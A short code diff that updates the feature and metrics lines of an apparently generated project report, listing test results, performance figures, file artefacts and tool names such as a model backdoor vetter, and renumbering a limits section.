+        "- Verified metrics & docs: 126/126 unit tests PASS across 20 suites (incl. 4-layer gem-dashboard vet supply-chain engine and Dual-Layer Plain-English Inspector in GTK3 & Qt6), 63,766.4 ev/s SQLite WAL throughput across 50,000 rows, 0.008 ms lookup p95, 27.185 ms tick p95 on 20,000-row GUI bursts, 14/14 bundled proofs/ PASS, evidence/synchronous_observer_bisimulation_v1.json, src/caustic/data/gem_functiongemma_lora_r8.npz (1.41 MB), SHA384SUMS.txt verified, AGENT_QUICKSTART.md, RELEASE_NOTES.md, and 3 live MP4 screencasts (media/gem_entry019_small_models_live.mp4, media/gem_entry020_functiongemma_lora_live.mp4, media/gem_entry021_absorb_and_live_fix.mp4).",
+        "- Built-in tools: 6 live layers (Dominator CLR through F16 weight patch), 4-layer gem-dashboard vet open-weight backdoor vetter (0-token GGUF/SVD, trigger fuzzer, Cross-Family Tool VPIN, Dominator CLR egress firewall), Dual-Layer Inspector (0-token Plain-English Summary + async local Explain above immutable SHA-384 raw logs), Blue Optics Canvas + Halbwachs 6 -> 3 + Clickable Flip Radar + 0-token Flip Autopsy, 270M FunctionGemma LoRA coprocessor (24/24, 0/24 spillover), 0-Peer Seismograph, Frontier AI Lab 5-engine suite, single-instance session absorb IPC, shared finding pinning, and 10 prompt-powered FAQ guides.",
         "",
         "## 3. Model Research Registry (60 Tested Checkpoints Across 10 Categories)",
         *model_lines,
         "",
-        "## 4. Documented Counterexamples & Honest Limits (F1-F28)",
+        "## 4. Documented Counterexamples & Honest Limits (F1-F30)",
         *ce_lines,
         "",
     ]
